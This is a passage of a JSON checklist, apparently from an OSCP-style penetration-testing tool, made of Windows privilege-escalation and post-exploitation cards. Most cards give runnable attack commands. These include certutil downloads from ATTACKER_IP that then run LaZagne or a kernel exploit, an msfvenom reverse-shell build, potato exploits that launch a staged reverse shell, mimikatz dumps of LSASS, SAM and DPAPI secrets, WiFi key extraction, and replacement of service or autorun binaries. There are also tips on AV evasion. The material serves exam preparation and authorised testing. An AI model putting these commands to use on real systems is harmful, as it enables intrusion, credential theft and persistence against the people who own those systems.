+  "interpretation": "Spooler must be running AND the build must be unpatched - the service being up on its own is not proof of exploitability, since the patch disables the vulnerable behaviour while leaving the service running. A failed exploit against a running spooler usually means it is patched, so treat that as a negative rather than retrying endlessly. The exploit script is a common AV target; a block is a tooling problem, not evidence of patching. Note that this adds a visible local admin account with a password you set, which is noisy and should be cleaned up; where the quieter DLL-as-SYSTEM variant is an option it leaves less behind. Confirm the new account really landed in Administrators before relying on it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The new local admin was created and you have a shell as it - escalation complete"
+   },
+   {
+    "set": "done_none",
+    "when": "Spooler is stopped, or the exploit fails cleanly against a running spooler - build is patched, move on"
+   },
+   {
+    "set": "review",
+    "when": "The exploit ran but you cannot confirm the admin account - re-check net localgroup administrators"
+   },
+   {
+    "set": "blocked",
+    "when": "The exploit script is killed by AV - use an evasive build or another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "net localgroup administrators hacker",
+    "explanation": "Verify the new account really landed in the Administrators group"
+   },
+   {
+    "cmd": "runas /user:hacker cmd.exe",
+    "explanation": "Switch to the new admin account for an elevated shell"
+   }
+  ],
+  "conditional": {
+   "when": "the Print Spooler service is running and the build is unpatched for PrintNightmare (CVE-2021-1675 / CVE-2021-34527)"
+  }
+ },
+ {
+  "id": "v3-wpe-6",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Potato variants — which one to use",
+  "description": "All potato exploits abuse SeImpersonatePrivilege for SYSTEM. Different variants work on different Windows versions. Try them in order: PrintSpoofer → GodPotato → SweetPotato → JuicyPotato.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i \"Impersonate\"",
+    "explanation": "Confirm SeImpersonatePrivilege is present - the prerequisite for every variant below"
+   },
+   {
+    "cmd": "PrintSpoofer64.exe -i -c cmd",
+    "explanation": "PrintSpoofer: simplest, covers Windows 10 and Server 2016/2019 - try first"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PrintSpoofer",
+    "url": "https://github.com/itm4n/PrintSpoofer"
+   },
+   {
+    "label": "GodPotato",
+    "url": "https://github.com/BeichenDream/GodPotato"
+   },
+   {
+    "label": "JuicyPotatoNG",
+    "url": "https://github.com/antonioCoco/JuicyPotatoNG"
+   },
+   {
+    "label": "SweetPotato",
+    "url": "https://github.com/CCob/SweetPotato"
+   },
+   {
+    "label": "RoguePotato",
+    "url": "https://github.com/antonioCoco/RoguePotato"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Token Impersonation (SeImpersonate)",
+    "url": "https://usersince99.medium.com/windows-privilege-escalation-token-impersonation-seimpersonateprivilege-364b61017070"
+   },
+   {
+    "label": "Windows PrivEsc using Potato",
+    "url": "https://www.hackingarticles.in/privilege-escalation-on-windows-7810-server-2008-server-2012-using-potato/"
+   },
+   {
+    "label": "Windows PrivEsc: SeImpersonate",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-seimpersonateprivilege/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Pick the right potato variant for this Windows build when abusing SeImpersonatePrivilege for SYSTEM.",
+  "env": "windows",
+  "expected": "Each variant either returns a SYSTEM shell or fails in a way that points to the next one: PrintSpoofer and GodPotato print an impersonation message; JuicyPotato needs a valid CLSID for the exact OS; RoguePotato needs your attacker IP for the OXID redirect.",
+  "interpretation": "This is a selection guide, not a sequence to run end to end: the variant that works is decided by the Windows build, so match it rather than running all of them blindly. PrintSpoofer is the simplest and covers Windows 10 / Server 2016-2019; GodPotato reaches Windows 8 through Server 2022; JuicyPotato works on the older 7/8/2008/2012/2016 family but needs a CLSID valid for that exact OS, and fails silently with the wrong one; RoguePotato targets Server 2019 and needs ATTACKER_IP to redirect the OXID resolver, so it will not work without that reachable. Every one of them requires SeImpersonatePrivilege to be present first - without it, none apply. All substitute a reverse-shell payload path (rev.exe) that you must stage, with a listener up.",
+  "alternatives": [
+   {
+    "cmd": "GodPotato.exe -cmd 'C:\\Windows\\Temp\\rev.exe'",
+    "explanation": "GodPotato - Windows 8+ through Server 2022; the broad modern choice",
+    "note": "Needs the .NET Framework present on the target."
+   },
+   {
+    "cmd": "SweetPotato.exe -e EfsRpc -p C:\\Windows\\Temp\\rev.exe",
+    "explanation": "SweetPotato - bundles several techniques (EfsRpc, SpoolSS, PrintBug); switch -e if one fails"
+   },
+   {
+    "cmd": "JuicyPotato.exe -l 1337 -p C:\\Windows\\Temp\\rev.exe -t * -c {F87B28F1-DA9A-4F35-8EC0-800EFCF26B83}",
+    "explanation": "JuicyPotato - older 7/8/2008/2012/2016 family; requires a CLSID valid for that exact OS",
+    "note": "The wrong CLSID fails silently; look up one for the target build."
+   },
+   {
+    "cmd": "RoguePotato.exe -r ATTACKER_IP -e 'C:\\Windows\\Temp\\rev.exe' -l 9999",
+    "explanation": "RoguePotato - Server 2019; redirects the OXID resolver through your attacker IP",
+    "note": "Needs ATTACKER_IP reachable from the target and a redirector/socat on your side."
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-7",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "DPAPI credential decryption",
+  "description": "Windows Data Protection API stores encrypted credentials for browsers, RDP, WiFi, etc. With local admin, you can decrypt these for plaintext passwords that may work on other machines.",
+  "commands": [
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"dpapi::cred /in:C:\\Users\\user\\AppData\\Roaming\\Microsoft\\Credentials\\*\" \"exit\"",
+    "explanation": "List the DPAPI credential blobs stored for a user"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::dpapi\" \"exit\"",
+    "explanation": "Extract the DPAPI master keys from LSASS (needs elevation)"
+   },
+   {
+    "cmd": "SharpDPAPI.exe credentials /server:$IP",
+    "explanation": "SharpDPAPI: automate the credential extraction"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "SharpDPAPI",
+    "url": "https://github.com/GhostPack/SharpDPAPI"
+   },
+   {
+    "label": "DonPAPI",
+    "url": "https://github.com/login-securite/DonPAPI"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   }
+  ],
+  "kind": "check",
+  "objective": "With admin access, decrypt stored DPAPI secrets (credentials, browser logins) for plaintext passwords to reuse elsewhere.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "Local administrator on the target (DPAPI master keys live in LSASS/protected storage)",
+    "need": "root"
+   },
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "The blob listing shows each stored credential and the master key GUID it needs. With the master keys from LSASS, the blobs decrypt to plaintext (saved RDP, scheduled-task, browser or service credentials). SharpDPAPI/SharpChrome print the recovered secrets directly.",
+  "interpretation": "DPAPI decryption needs the user master key, and there are two ways to get it: pull it from LSASS (which requires local admin/elevation, and runs into the same AV and LSASS-protection issues as any LSASS access), or decrypt the master key file offline with the user's own password. If you already know the user's password, the offline impacket-dpapi route avoids touching LSASS entirely. The value here is credential reuse - DPAPI often yields plaintext for accounts whose hashes you could not crack, and those plaintexts frequently work on other machines in scope. A user with no stored blobs is a clean negative for that user; check each user profile. The GhostPack C# tools and mimikatz are standard AV targets, so a block is a tooling problem rather than an absence of secrets.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Decrypted a stored credential or browser login - use it and test reuse against other hosts"
+   },
+   {
+    "set": "done_none",
+    "when": "No DPAPI blobs stored for the users checked, or none decrypted to anything useful - a real negative"
+   },
+   {
+    "set": "review",
+    "when": "Blobs exist but you lack the master key - get it from LSASS or decrypt the key file with the user password"
+   },
+   {
+    "set": "blocked",
+    "when": "mimikatz/SharpDPAPI killed by AV and no offline key path available - try another credential source"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-dpapi masterkey -file masterkey_file -sid S-1-5-21-... -password 'userpassword'",
+    "explanation": "Offline: decrypt a DPAPI master key file with the user password, no LSASS access needed",
+    "note": "Best when you already hold the user's password; fill in the real SID and master key file."
+   },
+   {
+    "cmd": "SharpChrome.exe logins /server:$IP",
+    "explanation": "SharpChrome: pull Chrome saved passwords via DPAPI"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-8",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "WiFi and browser credential extraction",
+  "description": "Saved WiFi passwords and browser credentials often reuse the same passwords. Quick win for credential reuse attacks against other machines.",
+  "commands": [
+   {
+    "cmd": "netsh wlan show profiles",
+    "explanation": "List the saved WiFi profiles"
+   },
+   {
+    "cmd": "for /f \"tokens=2 delims=:\" %a in ('netsh wlan show profiles ^| findstr /i \"Profile\"') do @netsh wlan show profile name=%a key=clear 2>nul | findstr /i \"Key Content\"",
+    "explanation": "Dump the cleartext key for every saved WiFi profile in one command"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/LaZagne.exe C:\\Windows\\Temp\\laz.exe && C:\\Windows\\Temp\\laz.exe all",
+    "explanation": "LaZagne: sweep browsers, mail, WiFi, databases and sysadmin tools for stored passwords"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   },
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   }
+  ],
+  "kind": "check",
+  "objective": "Pull saved WiFi and browser passwords off the host as reuse candidates against other accounts and machines.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "netsh wlan show profiles lists profile names; the key=clear form prints the password in the Key Content field. The loop dumps all WiFi keys at once. LaZagne prints recovered credentials grouped by source.",
+  "interpretation": "The WiFi and browser passwords themselves rarely escalate on the box you are on - their value is credential reuse, because people reuse the same password for their domain or admin account. So treat every hit as a candidate to test against other accounts and hosts in scope, not as a local win. netsh wlan runs as a normal user and is a clean, low-noise check worth doing early. LaZagne is an EXE and a frequent AV target, so a block there is a tooling problem; the built-in netsh route keeps working regardless. A host with no saved WiFi or browser creds is a genuine negative - note it and move on rather than re-running with more tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Recovered a WiFi or browser password - add it to your list and test reuse elsewhere"
+   },
+   {
+    "set": "done_none",
+    "when": "No saved WiFi profiles and no stored browser creds - a real negative"
+   },
+   {
+    "set": "review",
+    "when": "Profiles exist but key=clear returned nothing, or LaZagne was partial - try the per-profile form and verify"
+   },
+   {
+    "set": "blocked",
+    "when": "LaZagne/SharpWeb killed by AV - rely on the built-in netsh commands"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "netsh wlan show profile name=\"WiFiName\" key=clear",
+    "explanation": "Show the cleartext key for one named WiFi profile"
+   },
+   {
+    "cmd": "SharpWeb.exe all",
+    "explanation": "SharpWeb: pull saved logins, history and bookmarks from Chrome/Firefox/Edge"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-9",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SAM/SYSTEM dump methods (multiple techniques)",
+  "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
+  "commands": [
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+    "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin)"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
+    "explanation": "Extract local account hashes offline on Kali"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   }
+  ],
+  "kind": "check",
+  "objective": "With admin, get a usable copy of the SAM and SYSTEM hives and extract local NTLM hashes for pass-the-hash.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "Local administrator (or SYSTEM) on the target",
+    "need": "root"
+   },
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The hive files pulled back to Kali for secretsdump"
+   }
+  ],
+  "expected": "reg save writes sam.bak and sys.bak. secretsdump prints the local accounts with their NTLM hashes, including Administrator, in the usual LM:NT format. The shadow-copy route gives the same hive files when reg save is blocked.",
+  "interpretation": "Pick the simplest method that works: reg save needs local admin and is the usual route; the Volume Shadow Copy path is the fallback when reg save is blocked or the live hive is locked; mimikatz lsadump::sam auto-elevates from admin but is the loudest and most AV-prone of the three. The product is the local Administrator NTLM hash, and on the exam its value is pass-the-hash - to this host's admin, and as a reuse test against other standalones and the AD set. Parse the hives on Kali rather than running an extractor on the target. Needing admin is the gate: if reg save returns access denied you do not yet have the rights, so escalate first - this is a post-escalation loot step, not an escalation itself.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hives dumped and secretsdump produced local hashes - pass-the-hash as Administrator and test reuse"
+   },
+   {
+    "set": "review",
+    "when": "reg save was blocked - fall back to the shadow-copy route and retry"
+   },
+   {
+    "set": "blocked",
+    "when": "reg save returns access denied - you are not admin yet, escalate before dumping"
+   },
+   {
+    "set": "done_none",
+    "when": "Hives dumped but they hold only your own or disabled accounts of no further use - recorded, nothing to reuse"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "wmic shadowcopy call create Volume='C:\\'",
+    "explanation": "Create a Volume Shadow Copy when the live hive is locked / reg save is blocked"
+   },
+   {
+    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam.bak",
+    "explanation": "Copy SAM out of the shadow copy"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"token::elevate\" \"lsadump::sam\" \"exit\"",
+    "explanation": "mimikatz on the target: auto-elevate from admin and read the SAM",
+    "note": "token::elevate gets SYSTEM from local admin; loud and frequently caught by AV."
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-10",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Unquoted service path exploitation (detailed)",
+  "description": "If a service has a path like C:\\Program Files\\Vuln Service\\app.exe (no quotes, spaces in path), Windows checks C:\\Program.exe, C:\\Program Files\\Vuln.exe first. Place your binary in the checked path.",
+  "commands": [
+   {
+    "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
+    "explanation": "Find auto-start services with unquoted paths containing spaces, outside C:\\Windows"
+   },
+   {
+    "cmd": "sc qc <ServiceName>",
+    "explanation": "Verify the config: BINARY_PATH_NAME really has spaces and no quotes"
+   },
+   {
+    "cmd": "icacls \"C:\\Program Files\\Vuln Service\"",
+    "explanation": "Check whether you can write to the intermediate directory where Windows will look"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "SharpUp",
+    "url": "https://github.com/GhostPack/SharpUp"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Complete Windows PrivEsc",
+    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
+   },
+   {
+    "label": "Windows PrivEsc: Unquoted Service Path",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-unquoted-service-path/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Confirm an unquoted service path is truly exploitable - writable intermediate directory plus restart rights - then plant a payload on it.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A reverse-shell payload named to match the path break (built on Kali with msfvenom) and a listener up"
+   }
+  ],
+  "expected": "The wmic line lists candidate services; sc qc confirms an unquoted BINARY_PATH_NAME with spaces; icacls on the intermediate directory shows (W)/(F) for your user. With all three, dropping Vuln.exe at C:\\Program Files\\Vuln.exe and restarting the service runs it as the service account.",
+  "interpretation": "An unquoted path is not a finding on its own - listing one proves nothing exploitable. All three conditions must hold: the path is unquoted and contains a space, you can write to one of the intermediate directories Windows probes (for C:\\Program Files\\Vuln Service\\app.exe it tries C:\\Program.exe then C:\\Program Files\\Vuln.exe), AND you can restart the service (or trigger a reboot) so the planted binary runs. The payload must be named for the break point (Vuln.exe for \"Vuln Service\") and placed at the exact probed path, and it must run as a higher privilege than you already hold to be worth anything. C:\\ itself is almost never user-writable, so the realistic write target is an intermediate directory under Program Files with loose ACLs. The msfvenom payload is built on Kali and will likely need AV evasion. Confirm the writable directory and restart rights before building anything.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Unquoted path plus a writable intermediate directory plus restart rights, and your binary ran - shell as the service account"
+   },
+   {
+    "set": "done_none",
+    "when": "Unquoted paths exist but none has a writable intermediate directory, or the service runs as your own privilege - not exploitable"
+   },
+   {
+    "set": "review",
+    "when": "A candidate looks right but you have not confirmed the writable directory or restart rights - verify before planting"
+   },
+   {
+    "set": "blocked",
+    "when": "The payload is caught by AV, or the service will not restart and no reboot is possible - adjust the payload or wait for a reboot"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o Vuln.exe",
+    "explanation": "Build the reverse-shell payload on Kali, named to match the path break (e.g. Vuln.exe)",
+    "note": "Metasploit/msfvenom payload; expect to need AV evasion on a defended host."
+   },
+   {
+    "cmd": "copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc stop <ServiceName> && sc start <ServiceName>",
+    "explanation": "Place the binary at the probed path and restart the service to trigger it"
+   }
+  ],
+  "conditional": {
+   "when": "a service has an unquoted path containing spaces AND you can write to an intermediate directory on that path AND you can restart the service"
+  }
+ },
+ {
+  "id": "v3-wpe-11",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Registry autorun exploitation",
+  "description": "Programs in Run/RunOnce registry keys execute at login. If the binary path is writable, replace it with your payload. Triggers when admin logs in.",
+  "commands": [
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "explanation": "List machine-wide autorun programs (HKLM Run) - these run at any user login"
+   },
+   {
+    "cmd": "icacls \"C:\\path\\to\\autorun\\binary.exe\"",
+    "explanation": "Check whether the autorun binary is writable by your user"
+   },
+   {
+    "cmd": "copy C:\\Windows\\Temp\\rev.exe \"C:\\path\\to\\autorun\\binary.exe\"",
+    "explanation": "Replace the autorun binary with your reverse shell - it fires at the next login"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: Registry Run Keys",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-logon-autostart-execution-registry-run-keys/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find a Run/RunOnce autorun whose binary you can overwrite, then replace it so it runs when a higher-privileged user logs in.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A reverse-shell payload staged and a listener up, and a reason to expect a privileged login"
+   }
+  ],
+  "expected": "reg query lists the autorun entries and their target paths. icacls shows whether you can write the target. After replacing an HKLM-Run binary, your payload runs the next time a user (ideally an admin) logs in and your listener catches that session.",
+  "interpretation": "Two things must hold and listing the keys proves neither. The autorun binary must be writable by you, AND a higher-privileged user must log in to trigger it - overwriting a binary that only ever runs as your own session gains nothing. HKLM Run fires for any user including admins, so it is the one to target; HKCU Run only runs for that one user. The catch on a standalone exam box is the trigger: if no privileged user ever logs in, a perfectly writable autorun never fires, so this is a wait-and-watch vector, not an instant win, and you should pursue a more direct path in parallel. Confirm the writable path with icacls and keep the original binary so you can restore it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A writable HKLM autorun binary plus a privileged login that triggered it - shell caught"
+   },
+   {
+    "set": "done_none",
+    "when": "Autorun entries exist but none point at a binary you can write - no autorun vector here"
+   },
+   {
+    "set": "review",
+    "when": "You replaced a writable autorun but no privileged login has happened yet - keep the listener up and work another vector meanwhile"
+   },
+   {
+    "set": "blocked",
+    "when": "reg query or the file write is denied - use an enumerator or another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "reg query HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "explanation": "HKCU Run key - only runs for the current user, so lower value unless that user is the target"
+   },
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce",
+    "explanation": "RunOnce entries - execute once at next login then delete themselves"
+   }
+  ],
+  "conditional": {
+   "when": "an autorun entry points at a binary you can write, and a higher-privileged user will log in (or you can cause a reboot/login) to trigger it"
+  }
+ },
+ {
+  "id": "v3-wpe-12",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Internal services on localhost",
+  "description": "Services bound to 127.0.0.1 are invisible from outside but often have weaker security. Use port forwarding to access them from your attacker machine.",
+  "commands": [
+   {
+    "cmd": "netstat -ano | findstr \"LISTENING\" | findstr \"127.0.0.1\"",
+    "explanation": "Find services listening only on localhost - your hidden attack surface"
+   },
+   {
+    "cmd": "netstat -ano | findstr \":8080 :8443 :3000 :5000 :9090\"",
+    "explanation": "Check for common internal web/app ports - admin panels, APIs, debug interfaces"
+   },
+   {
+    "cmd": "curl http://127.0.0.1:8080/ -v",
+    "explanation": "From the target, probe an internal service directly before building a tunnel"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "socat",
+    "url": "http://www.dest-unreach.org/socat/"
+   },
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find services bound to 127.0.0.1 on this host and reach them from Kali, since internal services are often weaker.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A chisel server on Kali and the chisel binary on the target, or SSH access for a local forward"
+   }
+  ],
+  "expected": "netstat lists 127.0.0.1:PORT lines you cannot reach from Kali. A direct curl on the target shows whether the service responds and what it is. After forwarding, the port is reachable from your Kali box and you enumerate it like any other service.",
+  "interpretation": "A 127.0.0.1-only listener is the finding; a service on 0.0.0.0 is already reachable and needs no tunnel. Probe it on the target first (curl) so you know what you are forwarding before spending time on a tunnel - a localhost admin panel or API is worth it, an internal health check is not. The chisel reverse forward depends on the Kali server being up and outbound access to ATTACKER_IP; a forward that never appears usually means the server is down, egress is filtered, or AV caught chisel, not that the service vanished. SSH -L is the clean alternative when SSH is available. This overlaps the port-forwarding card - use whichever is open, and remember internal does not mean exploitable until you actually enumerate it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A localhost-only service identified and forwarded out - enumerate it from Kali as a new target"
+   },
+   {
+    "set": "done_none",
+    "when": "netstat shows nothing bound only to localhost worth attacking - no hidden surface"
+   },
+   {
+    "set": "review",
+    "when": "A localhost service exists but the tunnel will not come up - check the Kali server, egress and AV"
+   },
+   {
+    "set": "blocked",
+    "when": "No tunneling tool works and SSH is unavailable - find another forwarding method"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "chisel.exe client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
+    "explanation": "Chisel reverse forward of the internal port back to Kali",
+    "note": "Needs the chisel server running on Kali and the client reaching ATTACKER_IP."
+   },
+   {
+    "cmd": "ssh -L 8080:127.0.0.1:8080 user@$IP",
+    "explanation": "SSH local forward when SSH access is available - no tool transfer needed"
+   }
+  ],
+  "conditional": {
+   "when": "netstat shows a service listening only on 127.0.0.1 that is worth attacking and not reachable from outside"
+  }
+ },
+ {
+  "id": "v3-wpe-13",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows Exploit Suggester & kernel exploits",
+  "description": "Match the target's OS version and patch level against known kernel exploits. Always run systeminfo and check for missing patches before attempting kernel exploits.",
+  "commands": [
+   {
+    "cmd": "systeminfo > sysinfo.txt",
+    "explanation": "Export systeminfo to a file for offline analysis on Kali"
+   },
+   {
+    "cmd": "python3 windows-exploit-suggester.py --database 2024-01-01-mssb.xlsx --systeminfo sysinfo.txt",
+    "explanation": "Run WES-NG against the saved systeminfo to list applicable CVEs"
+   },
+   {
+    "cmd": "wmic qfe list brief",
+    "explanation": "Alternatively, list installed hotfixes on the target to spot patch gaps"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "wesng (Exploit Suggester)",
+    "url": "https://github.com/bitsadmin/wesng"
+   },
+   {
+    "label": "Watson",
+    "url": "https://github.com/rasta-mouse/Watson"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/windows-privilege-escalation-for-oscp-and-beyond-cheat-sheet-b2c4a025dc6c"
+   },
+   {
+    "label": "Windows PrivEsc: Kernel Exploit",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-kernel-exploit/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Match the exact OS build and patch level against known kernel exploits to decide if one is a viable last-resort escalation.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "WES-NG and its database on Kali for the offline match"
+   }
+  ],
+  "expected": "systeminfo captures the build and hotfix list. WES-NG prints a list of candidate CVEs with their KB and severity. wmic qfe gives the installed-patch view. A short hotfix list on an old build is the promising case.",
+  "interpretation": "Kernel exploits are a last resort: config, token and credential vectors solve most exam boxes and a kernel exploit can blue-screen the target and force a revert. WES-NG output is a ranked candidate list, not a list of confirmed holes - it reasons from the systeminfo patch data, which may be incomplete, so verify the exact build against any exploit before running it. A current, patched build returning no realistic candidate is a complete negative: rule kernel out and return to the other vectors. This duplicates the earlier kernel-exploit card; work from whichever is open. If you do proceed, stage a precompiled, tested binary for the exact build and architecture rather than compiling on the target, and expect you may need a revert afterwards.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credible exploit matched to this exact build - stage a tested binary and try it as a last resort"
+   },
+   {
+    "set": "done_none",
+    "when": "Build is patched/current and no plausible candidate - rule kernel out, go back to config/token/credential vectors"
+   },
+   {
+    "set": "review",
+    "when": "WES-NG lists candidates but the patch data looks incomplete - verify the build before trusting it"
+   },
+   {
+    "set": "blocked",
+    "when": "systeminfo is unavailable or stripped - gather the build another way before matching"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "Transfer the chosen kernel exploit to the target"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "Run the kernel exploit",
+    "note": "Common ones here are old (MS16-032, MS15-051); a kernel exploit can crash the box, so expect a possible revert."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-postwin-standalone",
+  "phase": "Standalone: Windows Post-Exploitation",
+  "title": "Windows post-exploit — dump local creds & check for AD",
+  "description": "After getting admin/SYSTEM on a standalone Windows box: dump local SAM, check for stored creds, and check if the box is domain-joined. If it is — switch to AD Set workflow.",
+  "commands": [
+   {
+    "cmd": "impacket-secretsdump ./user:'password'@$IP",
+    "explanation": "SAM, LSA and cached credentials in one pass. The ./ prefix is local authentication"
